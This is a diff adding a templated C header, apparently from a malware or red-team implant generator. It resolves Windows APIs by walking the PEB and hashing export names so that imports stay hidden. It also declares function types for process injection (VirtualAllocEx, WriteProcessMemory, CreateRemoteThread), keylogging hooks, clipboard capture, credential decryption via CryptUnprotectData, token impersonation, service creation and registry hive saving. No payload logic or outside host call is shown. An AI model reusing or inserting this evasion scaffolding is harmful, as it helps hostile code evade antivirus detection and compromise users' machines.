@@ -1,0 +1,1775 @@
+#ifndef API_HASH_H
+#define API_HASH_H
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <tlhelp32.h>
+#include <mmsystem.h>
+#include <wincrypt.h>
+#include <shlobj.h>
+#include <shellapi.h>
+#include <objbase.h>
+#include <oleauto.h>
+#include <iphlpapi.h>
+#include <lm.h>
+#include <dsgetdc.h>
+#include <ntsecapi.h>
+#ifndef SECURITY_WIN32
+#define SECURITY_WIN32
+#endif
+#include <security.h>
+#include <winldap.h>
+#include <winber.h>
+#include <bcrypt.h>
+#include <winhttp.h>
+#include <wbemidl.h>
+
+typedef struct _MY_UNICODE_STRING {
+    USHORT Length;
+    USHORT MaximumLength;
+    PWSTR  Buffer;
+} MY_UNICODE_STRING;
+
+typedef struct _MY_LDR_DATA_TABLE_ENTRY {
+    LIST_ENTRY InLoadOrderLinks;
+    LIST_ENTRY InMemoryOrderLinks;
+    LIST_ENTRY InInitializationOrderLinks;
+    PVOID      DllBase;
+    PVOID      EntryPoint;
+    ULONG      SizeOfImage;
+    MY_UNICODE_STRING FullDllName;
+    MY_UNICODE_STRING BaseDllName;
+} MY_LDR_DATA_TABLE_ENTRY;
+
+typedef struct _MY_PEB_LDR_DATA {
+    ULONG      Length;
+    BOOLEAN    Initialized;
+    HANDLE     SsHandle;
+    LIST_ENTRY InLoadOrderModuleList;
+    LIST_ENTRY InMemoryOrderModuleList;
+} MY_PEB_LDR_DATA;
+
+typedef struct _MY_PEB {
+    BOOLEAN                InheritedAddressSpace;
+    BOOLEAN                ReadImageFileExecOptions;
+    BOOLEAN                BeingDebugged;
+    BOOLEAN                SpareBool;
+    HANDLE                 Mutant;
+    PVOID                  ImageBaseAddress;
+    MY_PEB_LDR_DATA       *Ldr;
+} MY_PEB;
+
+static inline unsigned long api_hash(const char *str) {
+    unsigned long h = 5381;
+    int c;
+    while ((c = *str++))
+        h = ((h << 5) + h) + c;
+    return h;
+}
+
+static inline HMODULE get_module_by_hash(unsigned long hash) {
+    MY_PEB *peb;
+#ifdef _WIN64
+    unsigned char *teb = (unsigned char*)__readgsqword(0x30);
+    peb = *(MY_PEB **)(teb + 0x60);
+#else
+    unsigned char *teb = (unsigned char*)__readfsdword(0x18);
+    peb = *(MY_PEB **)(teb + 0x30);
+#endif
+    LIST_ENTRY *head = &peb->Ldr->InMemoryOrderModuleList;
+    LIST_ENTRY *curr = head->Flink;
+
+    while (curr != head) {
+        MY_LDR_DATA_TABLE_ENTRY *entry = CONTAINING_RECORD(
+            curr, MY_LDR_DATA_TABLE_ENTRY, InMemoryOrderLinks);
+
+        unsigned long h = 5381;
+        PWSTR name = entry->BaseDllName.Buffer;
+        if (name) {
+            for (USHORT i = 0; i < entry->BaseDllName.Length / sizeof(WCHAR); i++) {
+                char c = (char)name[i];
+                if (c >= 'A' && c <= 'Z') c += 32;
+                h = ((h << 5) + h) + c;
+            }
+            if (h == hash) return (HMODULE)entry->DllBase;
+        }
+        curr = curr->Flink;
+    }
+    return NULL;
+}
+
+typedef HMODULE (WINAPI *_lla_fn_t)(LPCSTR);
+/* Holds real LoadLibraryA once api_hash_init acquires it — used by get_proc_by_hash
+   to load forward-target DLLs that aren't yet in the PEB */
+static _lla_fn_t _g_api_lla __attribute__((unused)) = NULL;
+
+static inline FARPROC get_proc_by_hash(HMODULE mod, unsigned long hash) {
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)mod;
+    PIMAGE_NT_HEADERS nt  = (PIMAGE_NT_HEADERS)((BYTE *)mod + dos->e_lfanew);
+    DWORD exp_rva  = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    DWORD exp_size = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].Size;
+    PIMAGE_EXPORT_DIRECTORY exp = (PIMAGE_EXPORT_DIRECTORY)((BYTE *)mod + exp_rva);
+
+    DWORD *names = (DWORD *)((BYTE *)mod + exp->AddressOfNames);
+    WORD  *ords  = (WORD  *)((BYTE *)mod + exp->AddressOfNameOrdinals);
+    DWORD *funcs = (DWORD *)((BYTE *)mod + exp->AddressOfFunctions);
+
+    for (DWORD i = 0; i < exp->NumberOfNames; i++) {
+        const char *name = (const char *)((BYTE *)mod + names[i]);
+        if (api_hash(name) == hash) {
+            DWORD fn_rva = funcs[ords[i]];
+            /* forwarded export: RVA falls inside export directory */
+            if (fn_rva >= exp_rva && fn_rva < exp_rva + exp_size) {
+                const char *fwd = (const char *)((BYTE *)mod + fn_rva);
+                /* fwd is "DLLNAME.FuncName" (e.g. "KERNELBASE.GetComputerNameA") */
+                const char *dot = fwd;
+                while (*dot && *dot != '.') dot++;
+                if (!*dot) return NULL;
+                /* build lowercased "dllname.dll" */
+                char dll_buf[136] = {0};
+                int  dll_len = (int)(dot - fwd);
+                if (dll_len < 1 || dll_len > 128) return NULL;
+                for (int j = 0; j < dll_len; j++) {
+                    char c = fwd[j];
+                    if (c >= 'A' && c <= 'Z') c += 32;
+                    dll_buf[j] = c;
+                }
+                dll_buf[dll_len]     = '.';
+                dll_buf[dll_len + 1] = 'd';
+                dll_buf[dll_len + 2] = 'l';
+                dll_buf[dll_len + 3] = 'l';
+                HMODULE fwd_mod = get_module_by_hash(api_hash(dll_buf));
+                if (!fwd_mod && _g_api_lla) {
+                    fwd_mod = (HMODULE)_g_api_lla(dll_buf);
+                }
+                if (!fwd_mod) return NULL;
+                return get_proc_by_hash(fwd_mod, api_hash(dot + 1));
+            }
+            return (FARPROC)((BYTE *)mod + fn_rva);
+        }
+    }
+    return NULL;
+}
+
+#define HASH_KERNEL32   {{ api_hashes.modules['kernel32.dll'] }}
+#define HASH_NTDLL      {{ api_hashes.modules['ntdll.dll'] }}
+#define HASH_USER32     {{ api_hashes.modules['user32.dll'] }}
+#define HASH_ADVAPI32   {{ api_hashes.modules['advapi32.dll'] }}
+#define HASH_WS2_32     {{ api_hashes.modules['ws2_32.dll'] }}
+#define HASH_GDI32      {{ api_hashes.modules['gdi32.dll'] }}
+#define HASH_WINMM      {{ api_hashes.modules['winmm.dll'] }}
+#define HASH_NETAPI32   {{ api_hashes.modules['netapi32.dll'] }}
+#define HASH_IPHLPAPI   {{ api_hashes.modules['iphlpapi.dll'] }}
+#define HASH_CRYPT32    {{ api_hashes.modules['crypt32.dll'] }}
+#define HASH_SHELL32    {{ api_hashes.modules['shell32.dll'] }}
+#define HASH_OLE32      {{ api_hashes.modules['ole32.dll'] }}
+#define HASH_OLEAUT32   {{ api_hashes.modules['oleaut32.dll'] }}
+#define HASH_BCRYPT     {{ api_hashes.modules['bcrypt.dll'] }}
+#define HASH_SECUR32    {{ api_hashes.modules['secur32.dll'] }}
+#define HASH_WINHTTP    {{ api_hashes.modules['winhttp.dll'] }}
+#define HASH_WININET    {{ api_hashes.modules['wininet.dll'] }}
+#define HASH_WLDAP32    {{ api_hashes.modules['wldap32.dll'] }}
+
+{% for name, hash_val in api_hashes.functions.items() %}
+#define HASH_{{ name }}  {{ hash_val }}
+{% endfor %}
+
+typedef HANDLE (WINAPI *fn_CreateFileA)(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+typedef BOOL   (WINAPI *fn_WriteFile)(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERLAPPED);
+typedef BOOL   (WINAPI *fn_ReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
+typedef BOOL   (WINAPI *fn_CloseHandle)(HANDLE);
+typedef LPVOID (WINAPI *fn_VirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL   (WINAPI *fn_VirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL   (WINAPI *fn_VirtualFree)(LPVOID, SIZE_T, DWORD);
+typedef BOOL   (WINAPI *fn_CreateProcessA)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+typedef FARPROC(WINAPI *fn_GetProcAddress)(HMODULE, LPCSTR);
+typedef HMODULE(WINAPI *fn_LoadLibraryA)(LPCSTR);
+typedef void   (WINAPI *fn_Sleep)(DWORD);
+typedef HANDLE (WINAPI *fn_CreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+typedef HMODULE(WINAPI *fn_GetModuleHandleA)(LPCSTR);
+typedef void   (WINAPI *fn_ExitProcess)(UINT);
+typedef DWORD  (WINAPI *fn_GetLastError)(void);
+typedef BOOL   (WINAPI *fn_FreeConsole)(void);
+typedef DWORD  (WINAPI *fn_WaitForSingleObject)(HANDLE, DWORD);
+typedef HANDLE (WINAPI *fn_CreateWaitableTimerA)(LPSECURITY_ATTRIBUTES, BOOL, LPCSTR);
+typedef BOOL   (WINAPI *fn_SetWaitableTimer)(HANDLE, const LARGE_INTEGER *, LONG, PTIMERAPCROUTINE, LPVOID, BOOL);
+typedef void   (WINAPI *fn_GetSystemInfo)(LPSYSTEM_INFO);
+typedef BOOL   (WINAPI *fn_GlobalMemoryStatusEx)(LPMEMORYSTATUSEX);
+typedef ULONGLONG (WINAPI *fn_GetTickCount64)(void);
+typedef BOOL   (WINAPI *fn_IsDebuggerPresent)(void);
+typedef HANDLE (WINAPI *fn_GetCurrentProcess)(void);
+typedef HWND   (WINAPI *fn_FindWindowA)(LPCSTR, LPCSTR);
+typedef BOOL   (WINAPI *fn_GetUserNameA)(LPSTR, LPDWORD);
+typedef BOOL   (WINAPI *fn_GetComputerNameA)(LPSTR, LPDWORD);
+typedef LPVOID (WINAPI *fn_VirtualAllocEx)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL   (WINAPI *fn_WriteProcessMemory)(HANDLE, LPVOID, LPCVOID, SIZE_T, SIZE_T *);
+typedef HANDLE (WINAPI *fn_CreateRemoteThread)(HANDLE, LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+typedef HANDLE (WINAPI *fn_OpenProcess)(DWORD, BOOL, DWORD);
+typedef HANDLE (WINAPI *fn_CreateFileMappingA)(HANDLE, LPSECURITY_ATTRIBUTES, DWORD, DWORD, DWORD, LPCSTR);
+typedef LPVOID (WINAPI *fn_MapViewOfFile)(HANDLE, DWORD, DWORD, DWORD, SIZE_T);
+typedef BOOL   (WINAPI *fn_UnmapViewOfFile)(LPCVOID);
+typedef LPVOID (WINAPI *fn_HeapAlloc)(HANDLE, DWORD, SIZE_T);
+typedef BOOL   (WINAPI *fn_HeapFree)(HANDLE, DWORD, LPVOID);
+typedef HANDLE (WINAPI *fn_GetProcessHeap)(void);
+typedef int    (WINAPI *fn_WSAStartup)(WORD, LPWSADATA);
+
+/* ── kernel32 — missing from original set ─────────────────────────────── */
+typedef BOOL   (WINAPI *fn_FlushInstructionCache)(HANDLE, LPCVOID, SIZE_T);
+typedef BOOL   (WINAPI *fn_FreeLibrary)(HMODULE);
+
+/* ── kernel32 additions ────────────────────────────────────────────────── */
+typedef PVOID  (WINAPI *fn_AddVectoredExceptionHandler)(ULONG, PVECTORED_EXCEPTION_HANDLER);
+typedef BOOL   (WINAPI *fn_ConnectNamedPipe)(HANDLE, LPOVERLAPPED);
+typedef BOOL   (WINAPI *fn_CopyFileA)(LPCSTR, LPCSTR, BOOL);
+typedef BOOL   (WINAPI *fn_CreateDirectoryA)(LPCSTR, LPSECURITY_ATTRIBUTES);
+typedef HANDLE (WINAPI *fn_CreateEventA)(LPSECURITY_ATTRIBUTES, BOOL, BOOL, LPCSTR);
+typedef HANDLE (WINAPI *fn_CreateEventW)(LPSECURITY_ATTRIBUTES, BOOL, BOOL, LPCWSTR);
+typedef HANDLE (WINAPI *fn_CreateMutexA)(LPSECURITY_ATTRIBUTES, BOOL, LPCSTR);
+typedef HANDLE (WINAPI *fn_CreateNamedPipeA)(LPCSTR, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, LPSECURITY_ATTRIBUTES);
+typedef BOOL   (WINAPI *fn_CreatePipe)(PHANDLE, PHANDLE, LPSECURITY_ATTRIBUTES, DWORD);
+typedef BOOL   (WINAPI *fn_CreateProcessW)(LPCWSTR, LPWSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION);
+typedef BOOL   (WINAPI *fn_CreateTimerQueueTimer)(PHANDLE, HANDLE, WAITORTIMERCALLBACK, PVOID, DWORD, DWORD, ULONG);
+typedef HANDLE (WINAPI *fn_CreateToolhelp32Snapshot)(DWORD, DWORD);
+typedef BOOL   (WINAPI *fn_DeleteFileA)(LPCSTR);
+typedef BOOL   (WINAPI *fn_DeleteFileW)(LPCWSTR);
+typedef BOOL   (WINAPI *fn_DeleteTimerQueueTimer)(HANDLE, HANDLE, HANDLE);
+typedef BOOL   (WINAPI *fn_DisconnectNamedPipe)(HANDLE);
+typedef BOOL   (WINAPI *fn_DuplicateHandle)(HANDLE, HANDLE, HANDLE, LPHANDLE, DWORD, BOOL, DWORD);
+typedef DWORD  (WINAPI *fn_ExpandEnvironmentStringsA)(LPCSTR, LPSTR, DWORD);
+typedef BOOL   (WINAPI *fn_FileTimeToSystemTime)(const FILETIME *, LPSYSTEMTIME);
+typedef BOOL   (WINAPI *fn_FindClose)(HANDLE);
+typedef HANDLE (WINAPI *fn_FindFirstFileA)(LPCSTR, LPWIN32_FIND_DATAA);
+typedef BOOL   (WINAPI *fn_FindNextFileA)(HANDLE, LPWIN32_FIND_DATAA);
+typedef BOOL   (WINAPI *fn_FlushFileBuffers)(HANDLE);
+typedef LPSTR  (WINAPI *fn_GetCommandLineA)(void);
+typedef DWORD  (WINAPI *fn_GetCurrentDirectoryA)(DWORD, LPSTR);
+typedef DWORD  (WINAPI *fn_GetCurrentProcessId)(void);
+typedef HANDLE (WINAPI *fn_GetCurrentThread)(void);
+typedef DWORD  (WINAPI *fn_GetCurrentThreadId)(void);
+typedef UINT   (WINAPI *fn_GetDriveTypeA)(LPCSTR);
+typedef DWORD  (WINAPI *fn_GetEnvironmentVariableA)(LPCSTR, LPSTR, DWORD);
+typedef BOOL   (WINAPI *fn_GetExitCodeProcess)(HANDLE, LPDWORD);
+typedef BOOL   (WINAPI *fn_GetExitCodeThread)(HANDLE, LPDWORD);
+typedef DWORD  (WINAPI *fn_GetFileAttributesA)(LPCSTR);
+typedef BOOL   (WINAPI *fn_GetFileAttributesExA)(LPCSTR, GET_FILEEX_INFO_LEVELS, LPVOID);
+typedef DWORD  (WINAPI *fn_GetFileSize)(HANDLE, LPDWORD);
+typedef BOOL   (WINAPI *fn_GetFileSizeEx)(HANDLE, PLARGE_INTEGER);
+typedef BOOL   (WINAPI *fn_GetFileTime)(HANDLE, LPFILETIME, LPFILETIME, LPFILETIME);
+typedef DWORD  (WINAPI *fn_GetFullPathNameA)(LPCSTR, DWORD, LPSTR, LPSTR *);
+typedef DWORD  (WINAPI *fn_GetLogicalDrives)(void);
+typedef DWORD  (WINAPI *fn_GetModuleFileNameA)(HMODULE, LPSTR, DWORD);
+typedef BOOL   (WINAPI *fn_GetOverlappedResult)(HANDLE, LPOVERLAPPED, LPDWORD, BOOL);
+typedef HANDLE (WINAPI *fn_GetStdHandle)(DWORD);
+typedef UINT   (WINAPI *fn_GetSystemDirectoryA)(LPSTR, UINT);
+typedef UINT   (WINAPI *fn_GetSystemDirectoryW)(LPWSTR, UINT);
+typedef void   (WINAPI *fn_GetSystemTimeAsFileTime)(LPFILETIME);
+typedef DWORD  (WINAPI *fn_GetTempPathA)(DWORD, LPSTR);
+typedef DWORD  (WINAPI *fn_GetTempPathW)(DWORD, LPWSTR);
+typedef BOOL   (WINAPI *fn_GetThreadContext)(HANDLE, LPCONTEXT);
+typedef DWORD  (WINAPI *fn_GetTickCount)(void);
+typedef UINT   (WINAPI *fn_GetWindowsDirectoryA)(LPSTR, UINT);
+typedef HGLOBAL(WINAPI *fn_GlobalAlloc)(UINT, SIZE_T);
+typedef LPVOID (WINAPI *fn_GlobalLock)(HGLOBAL);
+typedef SIZE_T (WINAPI *fn_GlobalSize)(HGLOBAL);
+typedef BOOL   (WINAPI *fn_GlobalUnlock)(HGLOBAL);
+typedef BOOL   (WINAPI *fn_LocalFileTimeToFileTime)(const FILETIME *, LPFILETIME);
+typedef HLOCAL (WINAPI *fn_LocalFree)(HLOCAL);
+typedef BOOL   (WINAPI *fn_Module32First)(HANDLE, LPMODULEENTRY32);
+typedef BOOL   (WINAPI *fn_Module32Next)(HANDLE, LPMODULEENTRY32);
+typedef int    (WINAPI *fn_MultiByteToWideChar)(UINT, DWORD, LPCSTR, int, LPWSTR, int);
+typedef HANDLE (WINAPI *fn_OpenEventA)(DWORD, BOOL, LPCSTR);
+typedef HANDLE (WINAPI *fn_OpenMutexA)(DWORD, BOOL, LPCSTR);
+typedef HANDLE (WINAPI *fn_OpenThread)(DWORD, BOOL, DWORD);
+typedef BOOL   (WINAPI *fn_PeekNamedPipe)(HANDLE, LPVOID, DWORD, LPDWORD, LPDWORD, LPDWORD);
+typedef BOOL   (WINAPI *fn_Process32First)(HANDLE, LPPROCESSENTRY32);
+typedef BOOL   (WINAPI *fn_Process32Next)(HANDLE, LPPROCESSENTRY32);
+typedef BOOL   (WINAPI *fn_QueryFullProcessImageNameA)(HANDLE, DWORD, LPSTR, PDWORD);
+typedef BOOL   (WINAPI *fn_QueryPerformanceCounter)(LARGE_INTEGER *);
+typedef BOOL   (WINAPI *fn_QueryPerformanceFrequency)(LARGE_INTEGER *);
+typedef BOOL   (WINAPI *fn_ReadProcessMemory)(HANDLE, LPCVOID, LPVOID, SIZE_T, SIZE_T *);
+typedef BOOL   (WINAPI *fn_ReleaseMutex)(HANDLE);
+typedef BOOL   (WINAPI *fn_RemoveDirectoryA)(LPCSTR);
+typedef DWORD  (WINAPI *fn_ResumeThread)(HANDLE);
+typedef BOOL   (WINAPI *fn_SetCurrentDirectoryA)(LPCSTR);
+typedef BOOL   (WINAPI *fn_SetDllDirectoryA)(LPCSTR);
+typedef BOOL   (WINAPI *fn_SetEndOfFile)(HANDLE);
+typedef BOOL   (WINAPI *fn_SetEvent)(HANDLE);
+typedef BOOL   (WINAPI *fn_SetFileAttributesA)(LPCSTR, DWORD);
+typedef DWORD  (WINAPI *fn_SetFilePointer)(HANDLE, LONG, PLONG, DWORD);
+typedef BOOL   (WINAPI *fn_SetFileTime)(HANDLE, const FILETIME *, const FILETIME *, const FILETIME *);
+typedef BOOL   (WINAPI *fn_SetHandleInformation)(HANDLE, DWORD, DWORD);
+typedef BOOL   (WINAPI *fn_SetNamedPipeHandleState)(HANDLE, LPDWORD, LPDWORD, LPDWORD);
+typedef BOOL   (WINAPI *fn_SetThreadContext)(HANDLE, const CONTEXT *);
+typedef DWORD  (WINAPI *fn_SuspendThread)(HANDLE);
+typedef BOOL   (WINAPI *fn_SystemTimeToFileTime)(const SYSTEMTIME *, LPFILETIME);
+typedef BOOL   (WINAPI *fn_TerminateProcess)(HANDLE, UINT);
+typedef BOOL   (WINAPI *fn_TerminateThread)(HANDLE, DWORD);
+typedef BOOL   (WINAPI *fn_Thread32First)(HANDLE, LPTHREADENTRY32);
+typedef BOOL   (WINAPI *fn_Thread32Next)(HANDLE, LPTHREADENTRY32);
+typedef BOOL   (WINAPI *fn_VirtualFreeEx)(HANDLE, LPVOID, SIZE_T, DWORD);
+typedef BOOL   (WINAPI *fn_VirtualProtectEx)(HANDLE, LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL   (WINAPI *fn_WaitNamedPipeA)(LPCSTR, DWORD);
+typedef int    (WINAPI *fn_WideCharToMultiByte)(UINT, DWORD, LPCWSTR, int, LPSTR, int, LPCSTR, LPBOOL);
+
+/* ── user32 additions ──────────────────────────────────────────────────── */
+typedef LRESULT(WINAPI *fn_CallNextHookEx)(HHOOK, int, WPARAM, LPARAM);
+typedef BOOL   (WINAPI *fn_CloseClipboard)(void);
+typedef BOOL   (WINAPI *fn_DestroyWindow)(HWND);
+typedef LRESULT(WINAPI *fn_DispatchMessageA)(const MSG *);
+typedef BOOL   (WINAPI *fn_EmptyClipboard)(void);
+typedef SHORT  (WINAPI *fn_GetAsyncKeyState)(int);
+typedef HANDLE (WINAPI *fn_GetClipboardData)(UINT);
+typedef DWORD  (WINAPI *fn_GetClipboardSequenceNumber)(void);
+typedef HDC    (WINAPI *fn_GetDC)(HWND);
+typedef HWND   (WINAPI *fn_GetDesktopWindow)(void);
+typedef HWND   (WINAPI *fn_GetForegroundWindow)(void);
+typedef HKL    (WINAPI *fn_GetKeyboardLayout)(DWORD);
+typedef SHORT  (WINAPI *fn_GetKeyState)(int);
+typedef int    (WINAPI *fn_GetSystemMetrics)(int);
+typedef int    (WINAPI *fn_GetWindowTextW)(HWND, LPWSTR, int);
+typedef DWORD  (WINAPI *fn_GetWindowThreadProcessId)(HWND, LPDWORD);
+typedef BOOL   (WINAPI *fn_OpenClipboard)(HWND);
+typedef BOOL   (WINAPI *fn_PeekMessageA)(LPMSG, HWND, UINT, UINT, UINT);
+typedef int    (WINAPI *fn_ReleaseDC)(HWND, HDC);
+typedef UINT   (WINAPI *fn_SendInput)(UINT, LPINPUT, int);
+typedef LRESULT(WINAPI *fn_SendMessageA)(HWND, UINT, WPARAM, LPARAM);
+typedef HANDLE (WINAPI *fn_SetClipboardData)(UINT, HANDLE);
+typedef HHOOK  (WINAPI *fn_SetWindowsHookExA)(int, HOOKPROC, HINSTANCE, DWORD);
+typedef int    (WINAPI *fn_ToUnicodeEx)(UINT, UINT, const BYTE *, LPWSTR, int, UINT, HKL);
+typedef BOOL   (WINAPI *fn_TranslateMessage)(const MSG *);
+typedef BOOL   (WINAPI *fn_UnhookWindowsHookEx)(HHOOK);
+
+/* ── advapi32 additions ────────────────────────────────────────────────── */
+typedef BOOL        (WINAPI *fn_AdjustTokenPrivileges)(HANDLE, BOOL, PTOKEN_PRIVILEGES, DWORD, PTOKEN_PRIVILEGES, PDWORD);
+typedef BOOL        (WINAPI *fn_AllocateAndInitializeSid)(PSID_IDENTIFIER_AUTHORITY, BYTE, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, DWORD, PSID *);
+typedef BOOL        (WINAPI *fn_ChangeServiceConfig2A)(SC_HANDLE, DWORD, LPVOID);
+typedef BOOL        (WINAPI *fn_ChangeServiceConfigA)(SC_HANDLE, DWORD, DWORD, DWORD, LPCSTR, LPCSTR, LPDWORD, LPCSTR, LPCSTR, LPCSTR, LPCSTR);
+typedef BOOL        (WINAPI *fn_CheckTokenMembership)(HANDLE, PSID, PBOOL);
+typedef BOOL        (WINAPI *fn_CloseServiceHandle)(SC_HANDLE);
+typedef BOOL        (WINAPI *fn_ControlService)(SC_HANDLE, DWORD, LPSERVICE_STATUS);
+typedef BOOL        (WINAPI *fn_CreateProcessAsUserA)(HANDLE, LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+typedef BOOL        (WINAPI *fn_CreateProcessWithTokenW)(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION);
+typedef SC_HANDLE   (WINAPI *fn_CreateServiceA)(SC_HANDLE, LPCSTR, LPCSTR, DWORD, DWORD, DWORD, DWORD, LPCSTR, LPCSTR, LPDWORD, LPCSTR, LPCSTR, LPCSTR);
+typedef BOOL        (WINAPI *fn_CryptAcquireContextA)(HCRYPTPROV *, LPCSTR, LPCSTR, DWORD, DWORD);
+typedef BOOL        (WINAPI *fn_CryptGenRandom)(HCRYPTPROV, DWORD, BYTE *);
+typedef BOOL        (WINAPI *fn_CryptReleaseContext)(HCRYPTPROV, DWORD);
+typedef BOOL        (WINAPI *fn_CryptUnprotectData)(DATA_BLOB *, LPWSTR *, DATA_BLOB *, PVOID, PVOID, DWORD, DATA_BLOB *);
+typedef BOOL        (WINAPI *fn_DeleteService)(SC_HANDLE);
+typedef BOOL        (WINAPI *fn_DuplicateTokenEx)(HANDLE, DWORD, LPSECURITY_ATTRIBUTES, SECURITY_IMPERSONATION_LEVEL, TOKEN_TYPE, PHANDLE);
+typedef PVOID       (WINAPI *fn_FreeSid)(PSID);
+typedef BOOL        (WINAPI *fn_GetTokenInformation)(HANDLE, TOKEN_INFORMATION_CLASS, LPVOID, DWORD, PDWORD);
+typedef BOOL        (WINAPI *fn_ImpersonateLoggedOnUser)(HANDLE);
+typedef BOOL        (WINAPI *fn_LogonUserA)(LPCSTR, LPCSTR, LPCSTR, DWORD, DWORD, PHANDLE);
+typedef BOOL        (WINAPI *fn_LookupAccountSidA)(LPCSTR, PSID, LPSTR, LPDWORD, LPSTR, LPDWORD, PSID_NAME_USE);
+typedef BOOL        (WINAPI *fn_LookupPrivilegeNameA)(LPCSTR, PLUID, LPSTR, LPDWORD);
+typedef BOOL        (WINAPI *fn_LookupPrivilegeValueA)(LPCSTR, LPCSTR, PLUID);
+typedef BOOL        (WINAPI *fn_OpenProcessToken)(HANDLE, DWORD, PHANDLE);
+typedef SC_HANDLE   (WINAPI *fn_OpenSCManagerA)(LPCSTR, LPCSTR, DWORD);
+typedef SC_HANDLE   (WINAPI *fn_OpenServiceA)(SC_HANDLE, LPCSTR, DWORD);
+typedef BOOL        (WINAPI *fn_QueryServiceStatusEx)(SC_HANDLE, SC_STATUS_TYPE, LPBYTE, DWORD, LPDWORD);
+typedef LONG        (WINAPI *fn_RegCloseKey)(HKEY);
+typedef LONG        (WINAPI *fn_RegConnectRegistryA)(LPCSTR, HKEY, PHKEY);
+typedef LONG        (WINAPI *fn_RegCreateKeyExA)(HKEY, LPCSTR, DWORD, LPSTR, DWORD, REGSAM, LPSECURITY_ATTRIBUTES, PHKEY, LPDWORD);
+typedef LONG        (WINAPI *fn_RegDeleteKeyA)(HKEY, LPCSTR);
+typedef LONG        (WINAPI *fn_RegDeleteTreeA)(HKEY, LPCSTR);
+typedef LONG        (WINAPI *fn_RegDeleteValueA)(HKEY, LPCSTR);
+typedef LONG        (WINAPI *fn_RegEnumKeyA)(HKEY, DWORD, LPSTR, DWORD);
+typedef LONG        (WINAPI *fn_RegEnumKeyExA)(HKEY, DWORD, LPSTR, LPDWORD, LPDWORD, LPSTR, LPDWORD, PFILETIME);
+typedef LONG        (WINAPI *fn_RegEnumValueA)(HKEY, DWORD, LPSTR, LPDWORD, LPDWORD, LPDWORD, LPBYTE, LPDWORD);
+typedef LONG        (WINAPI *fn_RegLoadKeyA)(HKEY, LPCSTR, LPCSTR);
+typedef LONG        (WINAPI *fn_RegOpenKeyExA)(HKEY, LPCSTR, DWORD, REGSAM, PHKEY);
+typedef LONG        (WINAPI *fn_RegQueryInfoKeyA)(HKEY, LPSTR, LPDWORD, LPDWORD, LPDWORD, LPDWORD, LPDWORD, LPDWORD, LPDWORD, LPDWORD, LPDWORD, PFILETIME);
+typedef LONG        (WINAPI *fn_RegQueryValueExA)(HKEY, LPCSTR, LPDWORD, LPDWORD, LPBYTE, LPDWORD);
+typedef LONG        (WINAPI *fn_RegQueryValueExW)(HKEY, LPCWSTR, LPDWORD, LPDWORD, LPBYTE, LPDWORD);
+typedef LONG        (WINAPI *fn_RegSaveKeyA)(HKEY, LPCSTR, LPSECURITY_ATTRIBUTES);
+typedef LONG        (WINAPI *fn_RegSetValueExA)(HKEY, LPCSTR, DWORD, DWORD, const BYTE *, DWORD);
+typedef LONG        (WINAPI *fn_RegUnLoadKeyA)(HKEY, LPCSTR);
+typedef BOOL        (WINAPI *fn_RevertToSelf)(void);
+typedef BOOL        (WINAPI *fn_StartServiceA)(SC_HANDLE, DWORD, LPCSTR *);
+
+/* ── ws2_32 additions ──────────────────────────────────────────────────── */
+typedef int    (WINAPI *fn_WSACleanup)(void);
+typedef int    (WINAPI *fn_WSAGetLastError)(void);
+typedef SOCKET (WINAPI *fn_accept)(SOCKET, struct sockaddr *, int *);
+typedef int    (WINAPI *fn_bind)(SOCKET, const struct sockaddr *, int);
+typedef int    (WINAPI *fn_closesocket)(SOCKET);
+typedef int    (WINAPI *fn_connect)(SOCKET, const struct sockaddr *, int);
+typedef void   (WINAPI *fn_freeaddrinfo)(struct addrinfo *);
+typedef int    (WINAPI *fn_getaddrinfo)(PCSTR, PCSTR, const struct addrinfo *, struct addrinfo **);
+typedef struct hostent *(WINAPI *fn_gethostbyname)(const char *);
+typedef int    (WINAPI *fn_getsockopt)(SOCKET, int, int, char *, int *);
+typedef unsigned long (WINAPI *fn_inet_addr)(const char *);
+typedef char * (WINAPI *fn_inet_ntoa)(struct in_addr);
+typedef int    (WINAPI *fn_ioctlsocket)(SOCKET, long, u_long *);
+typedef int    (WINAPI *fn_listen)(SOCKET, int);
+typedef int    (WINAPI *fn_recv)(SOCKET, char *, int, int);
+typedef int    (WINAPI *fn_recvfrom)(SOCKET, char *, int, int, struct sockaddr *, int *);
+typedef int    (WINAPI *fn_select)(int, fd_set *, fd_set *, fd_set *, const struct timeval *);
+typedef int    (WINAPI *fn_send)(SOCKET, const char *, int, int);
+typedef int    (WINAPI *fn_sendto)(SOCKET, const char *, int, int, const struct sockaddr *, int);
+typedef int    (WINAPI *fn_setsockopt)(SOCKET, int, int, const char *, int);
+typedef SOCKET (WINAPI *fn_socket)(int, int, int);
+
